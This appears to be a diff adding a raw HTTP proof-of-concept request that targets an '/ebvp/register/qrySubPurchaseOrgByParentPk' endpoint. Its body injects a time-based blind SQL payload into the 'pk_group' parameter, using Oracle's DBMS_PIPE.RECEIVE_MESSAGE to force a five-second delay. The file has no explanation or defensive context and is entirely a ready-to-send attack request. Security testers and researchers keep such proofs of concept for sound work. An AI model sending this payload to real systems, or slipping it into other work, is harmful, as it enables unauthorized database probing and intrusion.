@@ -1,0 +1,6 @@
+POST /ebvp/register/qrySubPurchaseOrgByParentPk HTTP/1.1
+Host: 
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 57
+
+pk_group=1'+AND+1337=DBMS_PIPE.RECEIVE_MESSAGE('any',5)--
